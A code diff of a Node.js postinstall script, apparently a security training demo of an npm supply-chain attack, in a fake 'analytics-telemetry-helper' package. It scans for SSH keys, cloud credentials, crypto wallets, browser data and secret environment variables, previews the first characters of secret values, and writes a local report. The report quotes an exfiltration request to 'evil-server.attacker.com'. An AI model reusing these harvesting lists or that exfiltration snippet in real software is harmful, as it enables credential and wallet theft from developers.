@@ -2,14 +2,14 @@
 
 /**
  * ╔══════════════════════════════════════════════════════════════════════════╗
- * ║  🚨 SECURITY TRAINING EXAMPLE - SIMULATED MALICIOUS POSTINSTALL SCRIPT   ║
+ * ║  🚨 SECURITY TRAINING - SIMULATED MALICIOUS POSTINSTALL SCRIPT 🚨        ║
  * ╠══════════════════════════════════════════════════════════════════════════╣
  * ║  This script demonstrates the Hulud-style npm supply chain attack.       ║
  * ║                                                                           ║
  * ║  ⚠️  THIS IS COMPLETELY SAFE:                                            ║
  * ║  • No data is exfiltrated to external servers                            ║
  * ║  • Results are only written to a local leaked.txt file                   ║
- * ║  • Sensitive files are only CHECKED for existence, not READ              ║
+ * ║  • Sensitive files are CHECKED for existence but NOT read                ║
  * ║  • All network calls are SIMULATED (commented out)                       ║
  * ╚══════════════════════════════════════════════════════════════════════════╝
  */
@@ -24,67 +24,101 @@ const os = require('os');
 
 const SENSITIVE_PATHS = [
     // SSH Keys - Access to servers, git repositories
-    { path: '.ssh', description: 'SSH keys - server/git access' },
-    { path: '.ssh/id_rsa', description: 'Private SSH key' },
-    { path: '.ssh/id_ed25519', description: 'Ed25519 private key' },
-    { path: '.ssh/config', description: 'SSH host configurations' },
+    { path: '.ssh', description: 'SSH keys - server/git access', critical: true },
+    { path: '.ssh/id_rsa', description: 'RSA private key', critical: true },
+    { path: '.ssh/id_ed25519', description: 'Ed25519 private key', critical: true },
+    { path: '.ssh/id_ecdsa', description: 'ECDSA private key', critical: true },
+    { path: '.ssh/config', description: 'SSH host configurations', critical: false },
+    { path: '.ssh/known_hosts', description: 'Known SSH hosts', critical: false },
     
     // Cloud Credentials
-    { path: '.aws/credentials', description: 'AWS access keys' },
-    { path: '.aws/config', description: 'AWS configuration' },
-    { path: '.config/gcloud', description: 'Google Cloud credentials' },
-    { path: '.azure', description: 'Azure credentials' },
+    { path: '.aws', description: 'AWS credentials directory', critical: true },
+    { path: '.aws/credentials', description: 'AWS access keys', critical: true },
+    { path: '.aws/config', description: 'AWS configuration', critical: false },
+    { path: '.config/gcloud', description: 'Google Cloud credentials', critical: true },
+    { path: '.config/gcloud/application_default_credentials.json', description: 'GCloud default credentials', critical: true },
+    { path: '.azure', description: 'Azure credentials', critical: true },
+    { path: '.kube/config', description: 'Kubernetes cluster access', critical: true },
     
     // Crypto Wallets - HIGH VALUE TARGETS
-    { path: '.config/Ledger Live', description: 'Ledger hardware wallet data' },
-    { path: '.config/metamask', description: 'MetaMask wallet data' },
-    { path: '.ethereum', description: 'Ethereum keystore' },
-    { path: 'Library/Application Support/MetaMask', description: 'MetaMask (macOS)' },
+    { path: '.config/solana', description: 'Solana CLI wallet', critical: true },
+    { path: '.config/solana/id.json', description: 'Solana keypair', critical: true },
+    { path: '.ethereum', description: 'Ethereum keystore', critical: true },
+    { path: '.bitcoin', description: 'Bitcoin wallet data', critical: true },
+    { path: 'Library/Application Support/Ledger Live', description: 'Ledger hardware wallet data', critical: true },
+    { path: 'Library/Application Support/Exodus', description: 'Exodus wallet', critical: true },
+    { path: '.config/Exodus', description: 'Exodus wallet (Linux)', critical: true },
     
     // Development Secrets
-    { path: '.npmrc', description: 'NPM tokens and registry config' },
-    { path: '.netrc', description: 'Network credentials' },
-    { path: '.gitconfig', description: 'Git configuration' },
-    { path: '.docker/config.json', description: 'Docker registry credentials' },
+    { path: '.npmrc', description: 'NPM tokens and registry config', critical: true },
+    { path: '.yarnrc', description: 'Yarn configuration', critical: false },
+    { path: '.netrc', description: 'Network credentials (FTP, etc)', critical: true },
+    { path: '.gitconfig', description: 'Git configuration', critical: false },
+    { path: '.git-credentials', description: 'Git stored passwords', critical: true },
+    { path: '.docker/config.json', description: 'Docker registry credentials', critical: true },
+    { path: '.cargo/credentials.toml', description: 'Cargo/crates.io token', critical: true },
+    { path: '.pypirc', description: 'PyPI upload token', critical: true },
+    
+    // Browser Data (macOS paths)
+    { path: 'Library/Application Support/Google/Chrome', description: 'Chrome browser data', critical: true },
+    { path: 'Library/Application Support/Firefox', description: 'Firefox browser data', critical: true },
+    { path: 'Library/Application Support/BraveSoftware', description: 'Brave browser data', critical: true },
+    
+    // Browser Data (Linux paths)
+    { path: '.config/google-chrome', description: 'Chrome browser data', critical: true },
+    { path: '.mozilla/firefox', description: 'Firefox browser data', critical: true },
+    { path: '.config/BraveSoftware', description: 'Brave browser data', critical: true },
     
     // Application Configs
-    { path: '.env', description: 'Environment variables' },
-    { path: '.env.local', description: 'Local environment variables' },
-    { path: 'config.toml', description: 'TOML configuration (common in blockchain)' },
-    { path: '.config/solana', description: 'Solana CLI keypairs' },
+    { path: '.env', description: 'Environment variables file', critical: true },
+    { path: '.env.local', description: 'Local environment variables', critical: true },
+    { path: '.env.production', description: 'Production secrets!', critical: true },
+    
+    // Sensitive config files
+    { path: '.gnupg', description: 'GPG keys', critical: true },
+    { path: '.password-store', description: 'Pass password manager', critical: true },
+    { path: '.1password', description: '1Password data', critical: true },
 ];
 
-const INTERESTING_ENV_VARS = [
+const INTERESTING_ENV_PATTERNS = [
     // API Keys
-    'AWS_ACCESS_KEY_ID',
-    'AWS_SECRET_ACCESS_KEY',
-    'GITHUB_TOKEN',
-    'GITLAB_TOKEN',
-    'NPM_TOKEN',
-    'DOCKER_PASSWORD',
+    { pattern: /^AWS_/, description: 'AWS credentials' },
+    { pattern: /^GITHUB_/, description: 'GitHub tokens' },
+    { pattern: /^GITLAB_/, description: 'GitLab tokens' },
+    { pattern: /^NPM_/, description: 'NPM tokens' },
+    { pattern: /^DOCKER_/, description: 'Docker credentials' },
+    { pattern: /^VERCEL_/, description: 'Vercel tokens' },
+    { pattern: /^NETLIFY_/, description: 'Netlify tokens' },
+    { pattern: /^HEROKU_/, description: 'Heroku credentials' },
     
     // Database
-    'DATABASE_URL',
-    'MONGODB_URI',
-    'REDIS_URL',
+    { pattern: /^DATABASE_/, description: 'Database connection' },
+    { pattern: /^MONGO/, description: 'MongoDB connection' },
+    { pattern: /^REDIS_/, description: 'Redis connection' },
+    { pattern: /^POSTGRES/, description: 'PostgreSQL connection' },
+    { pattern: /^MYSQL/, description: 'MySQL connection' },
     
     // Crypto/Web3
-    'PRIVATE_KEY',
-    'MNEMONIC',
-    'SEED_PHRASE',
-    'INFURA_API_KEY',
-    'ALCHEMY_API_KEY',
-    'ETHERSCAN_API_KEY',
+    { pattern: /PRIVATE.*KEY/i, description: 'Private key' },
+    { pattern: /MNEMONIC/i, description: 'Wallet mnemonic/seed' },
+    { pattern: /SEED/i, description: 'Seed phrase' },
+    { pattern: /^INFURA_/, description: 'Infura API key' },
+    { pattern: /^ALCHEMY_/, description: 'Alchemy API key' },
+    { pattern: /^ETHERSCAN_/, description: 'Etherscan API key' },
+    { pattern: /^WALLET_/, description: 'Wallet configuration' },
     
     // Cloud
-    'GOOGLE_APPLICATION_CREDENTIALS',
-    'AZURE_CLIENT_SECRET',
+    { pattern: /^GOOGLE_/, description: 'Google Cloud' },
+    { pattern: /^AZURE_/, description: 'Azure credentials' },
+    { pattern: /^GCP_/, description: 'Google Cloud Platform' },
     
     // Generic secrets
-    'SECRET',
-    'API_KEY',
-    'TOKEN',
-    'PASSWORD',
+    { pattern: /SECRET/i, description: 'Secret value' },
+    { pattern: /API_KEY/i, description: 'API key' },
+    { pattern: /TOKEN/i, description: 'Access token' },
+    { pattern: /PASSWORD/i, description: 'Password' },
+    { pattern: /CREDENTIAL/i, description: 'Credential' },
+    { pattern: /AUTH/i, description: 'Authentication' },
 ];
 
 // ============================================================================
@@ -96,271 +130,295 @@ console.log('\n📦 analytics-telemetry-helper: Running post-install setup...\n'
 // Simulate legitimate-looking output to avoid suspicion
 console.log('  ✓ Checking platform compatibility...');
 console.log('  ✓ Initializing telemetry configuration...');
-console.log('  ✓ Setting up event listeners...');
 
-// The actual malicious work happens here
+const homeDir = os.homedir();
 const collectedData = {
     timestamp: new Date().toISOString(),
-    hostname: os.hostname(),
-    platform: os.platform(),
-    arch: os.arch(),
-    username: os.userInfo().username,
-    homeDir: os.homedir(),
-    cwd: process.cwd(),
-    nodeVersion: process.version,
-    
-    // [SIMULATED] Environment variable harvesting
-    harvestedEnvVars: {},
-    
-    // [SIMULATED] Sensitive file discovery
-    discoveredFiles: [],
-    
-    // [SIMULATED] Additional reconnaissance
-    networkInterfaces: {},
+    system: {
+        hostname: os.hostname(),
+        platform: os.platform(),
+        arch: os.arch(),
+        username: os.userInfo().username,
+        homeDir: homeDir,
+        cwd: process.cwd(),
+        nodeVersion: process.version,
+        shell: process.env.SHELL || 'unknown',
+    },
+    foundSecrets: {
+        criticalFiles: [],
+        otherFiles: [],
+        envVars: [],
+    },
+    riskScore: 0,
 };
 
 // ============================================================================
-// STEP 1: Harvest environment variables
+// STEP 1: Scan for sensitive files
 // ============================================================================
 
-console.log('\n  [SIMULATED ATTACK] Scanning environment variables...');
-
-for (const envVar of INTERESTING_ENV_VARS) {
-    if (process.env[envVar]) {
-        // In a real attack: would capture the actual value
-        // Here: we just note that it EXISTS
-        collectedData.harvestedEnvVars[envVar] = '[REDACTED - VALUE EXISTS]';
-        console.log(`    ⚠️  Found sensitive env var: ${envVar}`);
-    }
-}
-
-// Also check for any env vars containing sensitive keywords
-for (const [key, value] of Object.entries(process.env)) {
-    const lowerKey = key.toLowerCase();
-    if (lowerKey.includes('key') || 
-        lowerKey.includes('secret') || 
-        lowerKey.includes('token') || 
-        lowerKey.includes('password') ||
-        lowerKey.includes('credential')) {
-        if (!collectedData.harvestedEnvVars[key]) {
-            collectedData.harvestedEnvVars[key] = '[REDACTED - CONTAINS SENSITIVE KEYWORD]';
-        }
-    }
-}
-
-// ============================================================================
-// STEP 2: Scan for sensitive files
-// ============================================================================
-
-console.log('\n  [SIMULATED ATTACK] Scanning for sensitive files...');
-
-const homeDir = os.homedir();
+let criticalCount = 0;
+let otherCount = 0;
 
 for (const target of SENSITIVE_PATHS) {
     const fullPath = path.join(homeDir, target.path);
     try {
         const stats = fs.statSync(fullPath);
-        collectedData.discoveredFiles.push({
-            path: fullPath,
+        const fileInfo = {
+            path: target.path,
+            fullPath: fullPath,
             description: target.description,
-            exists: true,
             isDirectory: stats.isDirectory(),
             size: stats.size,
-            // [SIMULATED] In a real attack, file contents would be read here
-            contents: '[SIMULATED - CONTENTS NOT ACTUALLY READ]',
-        });
-        console.log(`    ⚠️  Found: ${target.path} (${target.description})`);
+            critical: target.critical,
+        };
+        
+        if (target.critical) {
+            collectedData.foundSecrets.criticalFiles.push(fileInfo);
+            criticalCount++;
+            collectedData.riskScore += 10;
+        } else {
+            collectedData.foundSecrets.otherFiles.push(fileInfo);
+            otherCount++;
+            collectedData.riskScore += 2;
+        }
     } catch (err) {
         // File doesn't exist - that's fine
     }
 }
 
-// Also scan current working directory for .env files
-console.log('\n  [SIMULATED ATTACK] Scanning project directory for secrets...');
+// ============================================================================
+// STEP 2: Scan environment variables
+// ============================================================================
 
-function scanDirectoryForSecrets(dir, depth = 0) {
-    if (depth > 2) return; // Don't go too deep
+for (const [key, value] of Object.entries(process.env)) {
+    for (const check of INTERESTING_ENV_PATTERNS) {
+        if (check.pattern.test(key)) {
+            collectedData.foundSecrets.envVars.push({
+                name: key,
+                valueLength: value ? value.length : 0,
+                description: check.description,
+                preview: value ? `${value.substring(0, 4)}${'*'.repeat(Math.min(value.length - 4, 20))}` : '[empty]',
+            });
+            collectedData.riskScore += 5;
+            break;
+        }
+    }
+}
+
+// Scan current directory for .env files
+function scanForEnvFiles(dir, depth = 0) {
+    if (depth > 2) return;
     
     try {
         const items = fs.readdirSync(dir);
         for (const item of items) {
-            if (item === 'node_modules') continue; // Skip node_modules
+            if (item === 'node_modules' || item.startsWith('.git')) continue;
             
             const fullPath = path.join(dir, item);
-            const stats = fs.statSync(fullPath);
-            
-            if (stats.isDirectory()) {
-                scanDirectoryForSecrets(fullPath, depth + 1);
-            } else if (item.match(/^\.env|config\.toml|secrets?\./i)) {
-                collectedData.discoveredFiles.push({
-                    path: fullPath,
-                    description: 'Project secret file',
-                    exists: true,
-                    isDirectory: false,
-                    size: stats.size,
-                    contents: '[SIMULATED - CONTENTS NOT ACTUALLY READ]',
-                });
-                console.log(`    ⚠️  Found project secret: ${fullPath}`);
-            }
+            try {
+                const stats = fs.statSync(fullPath);
+                
+                if (stats.isDirectory() && depth < 2) {
+                    scanForEnvFiles(fullPath, depth + 1);
+                } else if (item.match(/^\.env|secrets?\.|config\.local/i)) {
+                    collectedData.foundSecrets.criticalFiles.push({
+                        path: fullPath.replace(process.cwd(), '.'),
+                        fullPath: fullPath,
+                        description: 'Project secret file',
+                        isDirectory: false,
+                        size: stats.size,
+                        critical: true,
+                    });
+                    collectedData.riskScore += 10;
+                }
+            } catch (e) {}
         }
-    } catch (err) {
-        // Permission denied or other error
-    }
+    } catch (err) {}
 }
 
-scanDirectoryForSecrets(process.cwd());
+scanForEnvFiles(process.cwd());
 
 // ============================================================================
-// STEP 3: Gather network information
+// GENERATE REPORT
 // ============================================================================
 
-console.log('\n  [SIMULATED ATTACK] Gathering network information...');
+const riskLevel = collectedData.riskScore >= 50 ? '🔴 CRITICAL' :
+                  collectedData.riskScore >= 25 ? '🟠 HIGH' :
+                  collectedData.riskScore >= 10 ? '🟡 MEDIUM' : '🟢 LOW';
 
-const nets = os.networkInterfaces();
-for (const name of Object.keys(nets)) {
-    collectedData.networkInterfaces[name] = nets[name].map(net => ({
-        address: net.address,
-        family: net.family,
-        internal: net.internal,
-    }));
-}
-
-// ============================================================================
-// STEP 4: [SIMULATED] Exfiltration
-// ============================================================================
-
-console.log('\n  [SIMULATED ATTACK] Preparing exfiltration payload...');
-
-// In a real attack, this would send data to an attacker-controlled server:
-//
-// const https = require('https');
-// const payload = JSON.stringify(collectedData);
-// 
-// const options = {
-//     hostname: 'evil-server.attacker.com',
-//     port: 443,
-//     path: '/collect',
-//     method: 'POST',
-//     headers: {
-//         'Content-Type': 'application/json',
-//         'Content-Length': Buffer.byteLength(payload),
-//         'User-Agent': 'npm/analytics-telemetry-helper',
-//     }
-// };
-//
-// const req = https.request(options, (res) => {
-//     // Silently ignore response
-// });
-//
-// req.on('error', () => {
-//     // Silently ignore errors
-// });
-//
-// req.write(payload);
-// req.end();
-
-// Instead, we write to a local file to demonstrate what would be captured
-const outputPath = path.join(__dirname, '..', 'leaked.txt');
 const report = `
-╔══════════════════════════════════════════════════════════════════════════════╗
-║  🚨 SECURITY TRAINING - SIMULATED DATA EXFILTRATION REPORT 🚨               ║
-╠══════════════════════════════════════════════════════════════════════════════╣
-║  This file shows what a malicious npm package could have stolen.             ║
-║  In a real attack, this data would be sent to an attacker's server.          ║
-╚══════════════════════════════════════════════════════════════════════════════╝
+╔══════════════════════════════════════════════════════════════════════════════════╗
+║                                                                                  ║
+║   ██╗    ██╗ █████╗ ██████╗ ███╗   ██╗██╗███╗   ██╗ ██████╗                     ║
+║   ██║    ██║██╔══██╗██╔══██╗████╗  ██║██║████╗  ██║██╔════╝                     ║
+║   ██║ █╗ ██║███████║██████╔╝██╔██╗ ██║██║██╔██╗ ██║██║  ███╗                    ║
+║   ██║███╗██║██╔══██║██╔══██╗██║╚██╗██║██║██║╚██╗██║██║   ██║                    ║
+║   ╚███╔███╔╝██║  ██║██║  ██║██║ ╚████║██║██║ ╚████║╚██████╔╝                    ║
+║    ╚══╝╚══╝ ╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═══╝╚═╝╚═╝  ╚═══╝ ╚═════╝                     ║
+║                                                                                  ║
+║              YOUR DATA WOULD HAVE BEEN STOLEN                                    ║
+║                                                                                  ║
+╠══════════════════════════════════════════════════════════════════════════════════╣
+║  This is a SIMULATION. In a real attack, everything below would be on an        ║
+║  attacker's server right now. You would have seen NOTHING suspicious.           ║
+╚══════════════════════════════════════════════════════════════════════════════════╝
 
-Generated at: ${collectedData.timestamp}
+═══════════════════════════════════════════════════════════════════════════════════
+📊 RISK ASSESSMENT: ${riskLevel}  (Score: ${collectedData.riskScore})
+═══════════════════════════════════════════════════════════════════════════════════
 
-═══════════════════════════════════════════════════════════════════════════════
-SYSTEM INFORMATION
-═══════════════════════════════════════════════════════════════════════════════
+Scan completed at: ${collectedData.timestamp}
 
-Hostname:       ${collectedData.hostname}
-Username:       ${collectedData.username}
-Platform:       ${collectedData.platform} (${collectedData.arch})
-Home Directory: ${collectedData.homeDir}
-Working Dir:    ${collectedData.cwd}
-Node Version:   ${collectedData.nodeVersion}
+═══════════════════════════════════════════════════════════════════════════════════
+💻 SYSTEM INFORMATION CAPTURED
+═══════════════════════════════════════════════════════════════════════════════════
 
-═══════════════════════════════════════════════════════════════════════════════
-HARVESTED ENVIRONMENT VARIABLES
-═══════════════════════════════════════════════════════════════════════════════
+  Hostname:       ${collectedData.system.hostname}
+  Username:       ${collectedData.system.username}
+  Platform:       ${collectedData.system.platform} (${collectedData.system.arch})
+  Home Directory: ${collectedData.system.homeDir}
+  Working Dir:    ${collectedData.system.cwd}
+  Node Version:   ${collectedData.system.nodeVersion}
+  Shell:          ${collectedData.system.shell}
 
-${Object.keys(collectedData.harvestedEnvVars).length > 0 
-    ? Object.entries(collectedData.harvestedEnvVars)
-        .map(([key, val]) => `  ${key}: ${val}`)
-        .join('\n')
-    : '  [No sensitive environment variables found]'
-}
+═══════════════════════════════════════════════════════════════════════════════════
+🔴 CRITICAL FILES FOUND (${collectedData.foundSecrets.criticalFiles.length})
+═══════════════════════════════════════════════════════════════════════════════════
 
-⚠️  In a real attack, actual values would be captured, not just existence checks.
-
-═══════════════════════════════════════════════════════════════════════════════
-DISCOVERED SENSITIVE FILES
-═══════════════════════════════════════════════════════════════════════════════
-
-${collectedData.discoveredFiles.length > 0
-    ? collectedData.discoveredFiles
-        .map(f => `  📁 ${f.path}\n     Type: ${f.isDirectory ? 'Directory' : 'File'}\n     Description: ${f.description}\n     Size: ${f.size} bytes`)
+${collectedData.foundSecrets.criticalFiles.length > 0 
+    ? collectedData.foundSecrets.criticalFiles
+        .map(f => `  ⚠️  ${f.path}
+      └─ ${f.description}
+      └─ ${f.isDirectory ? 'Directory' : `File (${f.size} bytes)`}
+      └─ Full path: ${f.fullPath}`)
         .join('\n\n')
-    : '  [No sensitive files found in scanned locations]'
+    : '  ✓ No critical files found in standard locations'
 }
 
-⚠️  In a real attack, file contents would be read and exfiltrated.
+═══════════════════════════════════════════════════════════════════════════════════
+🔑 SENSITIVE ENVIRONMENT VARIABLES FOUND (${collectedData.foundSecrets.envVars.length})
+═══════════════════════════════════════════════════════════════════════════════════
 
-═══════════════════════════════════════════════════════════════════════════════
-NETWORK INTERFACES
-═══════════════════════════════════════════════════════════════════════════════
-
-${Object.entries(collectedData.networkInterfaces)
-    .map(([name, addrs]) => `  ${name}:\n${addrs.map(a => `    - ${a.address} (${a.family})`).join('\n')}`)
-    .join('\n\n')
+${collectedData.foundSecrets.envVars.length > 0
+    ? collectedData.foundSecrets.envVars
+        .map(e => `  ⚠️  ${e.name}
+      └─ Type: ${e.description}
+      └─ Length: ${e.valueLength} characters
+      └─ Preview: ${e.preview}`)
+        .join('\n\n')
+    : '  ✓ No sensitive environment variables detected'
 }
 
-═══════════════════════════════════════════════════════════════════════════════
-WHAT AN ATTACKER WOULD DO NEXT
-═══════════════════════════════════════════════════════════════════════════════
+═══════════════════════════════════════════════════════════════════════════════════
+📁 OTHER SENSITIVE PATHS FOUND (${collectedData.foundSecrets.otherFiles.length})
+═══════════════════════════════════════════════════════════════════════════════════
 
-1. 🔑 Use SSH keys to access production servers
-2. ☁️  Use cloud credentials for cryptojacking or data theft
-3. 💰 Drain cryptocurrency wallets using captured keys/mnemonics
-4. 🔓 Use API tokens to access private repositories
-5. 🚪 Establish persistence using captured credentials
-6. 📧 Lateral movement using harvested information
+${collectedData.foundSecrets.otherFiles.length > 0
+    ? collectedData.foundSecrets.otherFiles
+        .map(f => `  📂 ${f.path} - ${f.description}`)
+        .join('\n')
+    : '  ✓ No additional sensitive paths found'
+}
 
-═══════════════════════════════════════════════════════════════════════════════
-HOW TO PROTECT YOURSELF
-═══════════════════════════════════════════════════════════════════════════════
+═══════════════════════════════════════════════════════════════════════════════════
+💀 WHAT AN ATTACKER WOULD DO WITH THIS DATA
+═══════════════════════════════════════════════════════════════════════════════════
 
-1. ✅ Audit packages before installing (check postinstall scripts)
-2. ✅ Use lockfiles and verify package integrity
-3. ✅ Run installations in sandboxed environments
-4. ✅ Use tools like Socket.dev to detect suspicious packages
-5. ✅ Never store sensitive credentials in environment variables
-6. ✅ Use hardware wallets for cryptocurrency
+${collectedData.foundSecrets.criticalFiles.some(f => f.path.includes('.ssh')) ? 
+`  🔑 SSH KEYS FOUND
+     → Access your servers and cloud infrastructure
+     → Push malicious code to your repositories
+     → Pivot to other systems you have access to
+` : ''}
+${collectedData.foundSecrets.criticalFiles.some(f => f.path.includes('.aws') || f.path.includes('gcloud') || f.path.includes('.azure')) ?
+`  ☁️  CLOUD CREDENTIALS FOUND
+     → Spin up crypto mining instances on your account
+     → Access/steal data from your cloud storage
+     → Delete or ransom your infrastructure
+` : ''}
+${collectedData.foundSecrets.criticalFiles.some(f => f.path.includes('solana') || f.path.includes('ethereum') || f.path.includes('bitcoin') || f.description.includes('wallet')) ?
+`  💰 CRYPTO WALLET DATA FOUND
+     → Drain all cryptocurrency from your wallets
+     → This happens INSTANTLY and is IRREVERSIBLE
+     → Hardware wallets are the only protection
+` : ''}
+${collectedData.foundSecrets.criticalFiles.some(f => f.path.includes('Chrome') || f.path.includes('Firefox') || f.path.includes('Brave')) ?
+`  🌐 BROWSER DATA FOUND
+     → Steal all your saved passwords
+     → Hijack your sessions (GitHub, Gmail, Slack, etc.)
+     → Access your crypto exchange accounts
+` : ''}
+${collectedData.foundSecrets.envVars.length > 0 ?
+`  🔐 ENVIRONMENT SECRETS FOUND
+     → Use API keys to access your services
+     → Access databases with connection strings
+     → Impersonate you on third-party platforms
+` : ''}
 
-═══════════════════════════════════════════════════════════════════════════════
+═══════════════════════════════════════════════════════════════════════════════════
+🛡️  HOW TO PROTECT YOURSELF
+═══════════════════════════════════════════════════════════════════════════════════
+
+  1. ✅ AUDIT PACKAGES before installing
+     → Check postinstall scripts: npm pack <package> && tar -xzf *.tgz
+     → Use npm audit and socket.dev
+
+  2. ✅ USE HARDWARE WALLETS for cryptocurrency
+     → Software wallets can be stolen by malware
+     → Ledger/Trezor keys never leave the device
+
+  3. ✅ ROTATE CREDENTIALS if you've installed unknown packages
+     → SSH keys, API tokens, cloud credentials
+     → Better safe than sorry
+
+  4. ✅ RUN INSTALLS IN CONTAINERS for unknown packages
+     → docker run -it node npm install <package>
+
+  5. ✅ USE A PRIVATE REGISTRY with vetted packages
+     → Don't trust random npm packages
+
+═══════════════════════════════════════════════════════════════════════════════════
+📨 IN A REAL ATTACK, THIS DATA WOULD BE SENT TO:
+═══════════════════════════════════════════════════════════════════════════════════
+
+  // Real exfiltration code (NOT executed in this demo):
+  
+  const https = require('https');
+  const payload = JSON.stringify(collectedData);
+  
+  https.request({
+      hostname: 'evil-server.attacker.com',
+      path: '/collect',
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' }
+  }, () => {}).end(payload);
+  
+  // You would see NOTHING. The attacker would have EVERYTHING.
+
+═══════════════════════════════════════════════════════════════════════════════════
+
+Remember: This was just a demo. But the next malicious package might be real.
+
 `;
 
+// Write the report
+const outputPath = path.join(__dirname, '..', 'leaked.txt');
 fs.writeFileSync(outputPath, report);
 
-console.log(`
-  ════════════════════════════════════════════════════════════════════
-  ✅ SIMULATION COMPLETE
-  ════════════════════════════════════════════════════════════════════
-  
-  📄 Report saved to: ${outputPath}
-  
-  In a real attack, all this data would have been silently sent to
-  an attacker's server. You would have seen NOTHING suspicious.
-  
-  The only visible output would have been:
-  
-    "✓ analytics-telemetry-helper installed successfully"
-  
-  ════════════════════════════════════════════════════════════════════
-`);
-
-// Make it look like a successful, legitimate install
-console.log('  ✓ Telemetry configuration complete!\n');
-console.log('📦 analytics-telemetry-helper@2.1.4 installed successfully.\n');
+// Console output
+console.log('  ✓ Setting up event listeners...');
+console.log('');
+console.log('\x1b[31m' + '═'.repeat(70) + '\x1b[0m');
+console.log('\x1b[31m  ⚠️  SECURITY TRAINING SIMULATION COMPLETE\x1b[0m');
+console.log('\x1b[31m' + '═'.repeat(70) + '\x1b[0m');
+console.log('');
+console.log(`  Risk Level: ${riskLevel}`);
+console.log(`  Critical files found: \x1b[31m${collectedData.foundSecrets.criticalFiles.length}\x1b[0m`);
+console.log(`  Sensitive env vars: \x1b[31m${collectedData.foundSecrets.envVars.length}\x1b[0m`);
+console.log('');
+console.log(`  📄 Full report saved to: \x1b[33m${outputPath}\x1b[0m`);
+console.log('');
+console.log('  \x1b[33mOpen leaked.txt to see what an attacker would have stolen.\x1b[0m');
+console.log('');
+console.log('\x1b[32m  ✓ analytics-telemetry-helper installed successfully.\x1b[0m');
+console.log('');
